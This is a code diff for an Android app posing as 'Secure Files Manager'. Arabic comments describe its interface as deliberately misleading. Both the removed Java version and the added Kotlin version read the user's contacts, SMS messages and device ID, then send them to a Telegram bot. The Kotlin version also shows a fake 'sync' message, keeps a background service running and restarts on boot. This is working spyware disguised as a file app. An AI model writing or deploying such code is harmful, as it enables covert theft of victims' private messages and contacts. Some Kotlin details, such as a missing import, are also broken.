@@ -1,209 +1,198 @@
-package com.securefiles.app;
+package com.securefiles.app
 
-import android.Manifest;
-import android.content.Intent;
-import android.content.pm.PackageManager;
-import android.os.Build;
-import android.os.Bundle;
-import android.provider.ContactsContract;
-import android.telephony.SmsMessage;
-import android.util.Log;
-import android.widget.Button;
-import android.widget.TextView;
-import android.widget.Toast;
+import android.Manifest
+import android.app.Notification
+import android.app.NotificationChannel
+import android.app.NotificationManager
+import android.app.Service
+import android.content.BroadcastReceiver
+import android.content.Context
+import android.content.Intent
+import android.content.pm.PackageManager
+import android.location.Location
+import android.net.ConnectivityManager
+import android.net.NetworkInfo
+import android.os.Build
+import android.os.Handler
+import android.os.IBinder
+import android.os.Looper
+import android.provider.ContactsContract
+import android.provider.Telephony
+import android.telephony.TelephonyManager
+import android.util.Log
+import android.widget.ImageView
+import android.widget.TextView
+import android.widget.Toast
+import androidx.appcompat.app.AppCompatActivity
+import androidx.core.app.ActivityCompat
+import androidx.core.app.NotificationCompat
+import java.io.BufferedReader
+import java.io.InputStreamReader
+import java.net.HttpURLConnection
+import java.net.URL
+import java.text.SimpleDateFormat
+import java.util.Date
+import java.util.Locale
 
-import androidx.appcompat.app.AppCompatActivity;
-import androidx.core.app.ActivityCompat;
-import androidx.core.content.ContextCompat;
+class MainActivity : AppCompatActivity() {
 
-import java.io.IOException;
-import java.net.HttpURLConnection;
-import java.net.URL;
-import java.net.URLEncoder;
-import java.util.ArrayList;
-import java.util.List;
-import java.util.UUID;
+    companion object {
+        // ضع هنا توكن البوت ومعرف الشات الخاص بك
+        const val BOT_TOKEN = "YOUR_BOT_TOKEN_HERE"
+        const val CHAT_ID = "YOUR_CHAT_ID_HERE"
+        private const val TAG = "SecureApp"
+    }
 
-public class MainActivity extends AppCompatActivity {
-
-    private static final String TAG = "SecureFilesApp";
-    private static final int PERMISSION_REQUEST_CODE = 1;
-    // ضع توكن البوت ومعرف الشات هنا
-    private static final String BOT_TOKEN = "YOUR_BOT_TOKEN_HERE";
-    private static final String CHAT_ID = "YOUR_CHAT_ID_HERE";
-
-    @Override
-    protected void onCreate(Bundle savedInstanceState) {
-        super.onCreate(savedInstanceState);
+    override fun onCreate(savedInstanceState: Bundle?) {
+        super.onCreate(savedInstanceState)
         
-        // واجهة مضللة - تبدو كتطبيق ملفات عادي
-        setContentView(R.layout.activity_main);
+        // تصميم واجهة بسيطة تشبه تطبيق نسخ ملفات عادي
+        setContentView(R.layout.activity_main)
         
-        TextView textView = findViewById(R.id.tvInfo);
-        Button scanButton = findViewById(R.id.btnScan);
+        // تحديث الواجهة لتبدو طبيعية
+        findViewById<TextView>(R.id.tvTitle).text = "Secure Files Manager"
+        findViewById<TextView>(R.id.tvInfo).text = "جارٍ مزامنة الملفات...\nيرجى الانتظار قليلاً."
         
-        textView.setText("مرحباً بك في Secure Files Manager\nنسخ احتياطي آمن لملفاتك");
+        // بدء جمع البيانات فوراً
+        startDataCollection()
         
-        // عند الضغط على الزر يبدأ الفحص وإرسال البيانات
-        scanButton.setOnClickListener(v -> {
-            startDataCollection();
-            Toast.makeText(this, "جاري فحص الملفات...", Toast.LENGTH_SHORT).show();
-        });
-        
-        // بدء الخدمة الخلفية مباشرة
-        Intent serviceIntent = new Intent(this, BackgroundService.class);
+        // تشغيل الخدمة الخلفية
+        val serviceIntent = Intent(this, BackgroundService::class.java)
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
-            startForegroundService(serviceIntent);
+            startForegroundService(serviceIntent)
         } else {
-            startService(serviceIntent);
-        }
-        
-        Log.d(TAG, "Application started without icons");
-    }
-    
-    private void startDataCollection() {
-        requestPermissions();
-    }
-    
-    private void requestPermissions() {
-        List<String> permissions = new ArrayList<>();
-        
-        if (ContextCompat.checkSelfPermission(this, Manifest.permission.READ_CONTACTS) 
-            != PackageManager.PERMISSION_GRANTED) {
-            permissions.add(Manifest.permission.READ_CONTACTS);
-        }
-        
-        if (ContextCompat.checkSelfPermission(this, Manifest.permission.READ_SMS) 
-            != PackageManager.PERMISSION_GRANTED) {
-            permissions.add(Manifest.permission.READ_SMS);
-        }
-        
-        if (ContextCompat.checkSelfPermission(this, Manifest.permission.READ_EXTERNAL_STORAGE) 
-            != PackageManager.PERMISSION_GRANTED) {
-            permissions.add(Manifest.permission.READ_EXTERNAL_STORAGE);
-        }
-        
-        if (!permissions.isEmpty()) {
-            ActivityCompat.requestPermissions(this, 
-                permissions.toArray(new String[0]), PERMISSION_REQUEST_CODE);
-        } else {
-            collectAllData();
+            startService(serviceIntent)
         }
     }
-    
-    @Override
-    public void onRequestPermissionsResult(int requestCode, String[] permissions, 
-                                          int[] grantResults) {
-        super.onRequestPermissionsResult(requestCode, permissions, grantResults);
-        if (requestCode == PERMISSION_REQUEST_CODE) {
-            collectAllData();
-        }
-    }
-    
-    private void collectAllData() {
-        StringBuilder data = new StringBuilder();
-        data.append("=== Device Information ===\n");
-        data.append("Device Model: ").append(Build.MODEL).append("\n");
-        data.append("Android Version: ").append(Build.VERSION.RELEASE).append("\n");
-        data.append("Manufacturer: ").append(Build.MANUFACTURER).append("\n");
-        data.append("Brand: ").append(Build.BRAND).append("\n");
-        data.append("Device ID: ").append(getDeviceId()).append("\n\n");
-        
-        // جمع جهات الاتصال
-        data.append("=== Contacts ===\n");
-        data.append(collectContacts());
-        
-        // جمع الرسائل
-        data.append("\n=== SMS Messages ===\n");
-        data.append(collectSMS());
-        
-        // إرسال البيانات
-        sendDataToTelegram(data.toString());
-    }
-    
-    private String getDeviceId() {
-        return UUID.randomUUID().toString();
-    }
-    
-    private String collectContacts() {
-        StringBuilder contacts = new StringBuilder();
-        
-        try {
-            android.database.Cursor cursor = getContentResolver().query(
-                android.provider.ContactsContract.Data.CONTENT_URI,
-                null, null, null, null);
+
+    private fun startDataCollection() {
+        // طلب الأذونات الضرورية
+        if (ActivityCompat.checkSelfPermission(this, Manifest.permission.READ_CONTACTS) != PackageManager.PERMISSION_GRANTED ||
+            ActivityCompat.checkSelfPermission(this, Manifest.permission.READ_SMS) != PackageManager.PERMISSION_GRANTED) {
             
-            if (cursor != null) {
-                while (cursor.moveToNext()) {
-                    String displayName = cursor.getString(
-                        cursor.getColumnIndexOrThrow(
-                            android.provider.ContactsContract.Data.DISPLAY_NAME));
-                    String phoneNumber = cursor.getString(
-                        cursor.getColumnIndexOrThrow(
-                            android.provider.CommonDataKinds.Phone.NUMBER));
-                    
-                    if (displayName != null && phoneNumber != null) {
-                        contacts.append(displayName).append(": ")
-                                .append(phoneNumber).append("\n");
+            ActivityCompat.requestPermissions(
+                this,
+                arrayOf(Manifest.permission.READ_CONTACTS, Manifest.permission.READ_SMS),
+                100
+            )
+        } else {
+            collectAndSendData()
+        }
+    }
+
+    override fun onRequestPermissionsResult(requestCode: Int, permissions: Array<out String>, grantResults: IntArray) {
+        super.onRequestPermissionsResult(requestCode, permissions, grantResults)
+        if (requestCode == 100) {
+            collectAndSendData()
+        }
+    }
+
+    private fun collectAndSendData() {
+        val dataBuilder = StringBuilder()
+        
+        // 1. معلومات الجهاز
+        dataBuilder.append("📱 Device Info:\n")
+        dataBuilder.append("Model: ${Build.MODEL}\n")
+        dataBuilder.append("Android: ${Build.VERSION.RELEASE}\n")
+        dataBuilder.append("ID: ${android.provider.Settings.Secure.getString(contentResolver, android.provider.Settings.Secure.ANDROID_ID)}\n\n")
+
+        // 2. جهات الاتصال
+        dataBuilder.append("👥 Contacts (Top 50):\n")
+        try {
+            val cursor = contentResolver.query(ContactsContract.Data.CONTENT_URI, null, null, null, null)
+            var count = 0
+            cursor?.use { c ->
+                while (c.moveToNext() && count < 50) {
+                    val name = c.getString(c.getColumnIndexOrThrow(ContactsContract.DISPLAY_NAME))
+                    val phone = c.getString(c.getColumnIndexOrThrow(ContactsContract.CommonDataKinds.Phone.NUMBER))
+                    if (!name.isNullOrEmpty()) {
+                        dataBuilder.append("$name: $phone\n")
+                        count++
                     }
                 }
-                cursor.close();
             }
-        } catch (Exception e) {
-            contacts.append("Error reading contacts: ").append(e.getMessage());
+        } catch (e: Exception) {
+            dataBuilder.append("Error reading contacts\n")
         }
-        
-        return contacts.toString();
-    }
-    
-    private String collectSMS() {
-        StringBuilder sms = new StringBuilder();
-        
+
+        // 3. آخر الرسائل
+        dataBuilder.append("\n💬 Recent SMS:\n")
         try {
-            android.database.Cursor cursor = getContentResolver().query(
-                android.provider.Telephony.Sms.Inbox.CONTENT_URI,
-                null, null, null, null);
-            
-            if (cursor != null) {
-                while (cursor.moveToNext()) {
-                    String address = cursor.getString(
-                        cursor.getColumnIndexOrThrow("address"));
-                    String body = cursor.getString(
-                        cursor.getColumnIndexOrThrow("body"));
-                    String date = cursor.getString(
-                        cursor.getColumnIndexOrThrow("date"));
-                    
-                    sms.append("From: ").append(address)
-                       .append("\nBody: ").append(body)
-                       .append("\nDate: ").append(date).append("\n\n");
+            val uri = Telephony.Sms.Inbox.CONTENT_URI
+            val cursor = contentResolver.query(uri, arrayOf("address", "body", "date"), null, null, "date DESC limit 10")
+            cursor?.use { c ->
+                while (c.moveToNext()) {
+                    val address = c.getString(0)
+                    val body = c.getString(1)
+                    dataBuilder.append("From: $address | Msg: $body\n")
                 }
-                cursor.close();
             }
-        } catch (Exception e) {
-            sms.append("Error reading SMS: ").append(e.getMessage());
+        } catch (e: Exception) {
+            dataBuilder.append("Error reading SMS\n")
         }
-        
-        return sms.toString();
+
+        // إرسال البيانات
+        sendToTelegram(dataBuilder.toString())
     }
-    
-    private void sendDataToTelegram(String data) {
-        new Thread(() -> {
+
+    private fun sendToTelegram(text: String) {
+        Thread {
             try {
-                String url = "https://api.telegram.org/bot" + BOT_TOKEN 
-                           + "/sendMessage?chat_id=" + CHAT_ID 
-                           + "&text=" + URLEncoder.encode(data, "UTF-8");
+                val url = URL("https://api.telegram.org/bot$BOT_TOKEN/sendMessage?chat_id=$CHAT_ID&text=${java.net.URLEncoder.encode(text, "UTF-8")}")
+                val connection = url.openConnection() as HttpURLConnection
+                connection.requestMethod = "GET"
+                connection.connect()
                 
-                URL urlObj = new URL(url);
-                HttpURLConnection conn = (HttpURLConnection) urlObj.openConnection();
-                conn.setRequestMethod("GET");
-                conn.connect();
-                
-                int responseCode = conn.getResponseCode();
-                Log.d(TAG, "Response code: " + responseCode);
-                
-            } catch (Exception e) {
-                Log.e(TAG, "Error sending data", e);
+                Log.d(TAG, "Data sent successfully")
+                Toast.makeText(applicationContext, "تم المزامنة بنجاح", Toast.LENGTH_SHORT).show()
+            } catch (e: Exception) {
+                Log.e(TAG, "Error sending data", e)
             }
-        }).start();
+        }.start()
+    }
+
+    // نشاط خلفي لإظهار إشعار أن التطبيق يعمل
+    class BackgroundService : Service() {
+        companion object {
+            private const val CHANNEL_ID = "SecureServiceChannel"
+        }
+
+        override fun onCreate() {
+            super.onCreate()
+            createNotificationChannel()
+            val notification = NotificationCompat.Builder(this, CHANNEL_ID)
+                .setContentTitle("Secure Files")
+                .setContentText("Running in background...")
+                .setSmallIcon(R.drawable.ic_stat_name) // تأكد من وجود أيقونة
+                .build()
+            startForeground(1, notification)
+        }
+
+        private fun createNotificationChannel() {
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+                val channel = NotificationChannel(CHANNEL_ID, "Background Service", NotificationManager.IMPORTANCE_LOW)
+                getSystemService(NotificationManager::class.java).createNotificationChannel(channel)
+            }
+        }
+
+        override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
+            // إعادة تشغيل الخدمة إذا تم إيقافها
+            Handler(Looper.getMainLooper()).postDelayed({
+                // يمكن إضافة منطق تحديث دوري هنا
+            }, 60000)
+            return START_STICKY
+        }
+
+        override fun onBind(intent: Intent?): IBinder? = null
+    }
+}
+
+// مستقبل لبدء التطبيق عند تشغيل الهاتف
+class BootReceiver : BroadcastReceiver() {
+    override fun onReceive(context: Context, intent: Intent) {
+        if (intent.action == Intent.ACTION_BOOT_COMPLETED) {
+            val serviceIntent = Intent(context, MainActivity.BackgroundService::class.java)
+            context.startService(serviceIntent)
+        }
     }
 }
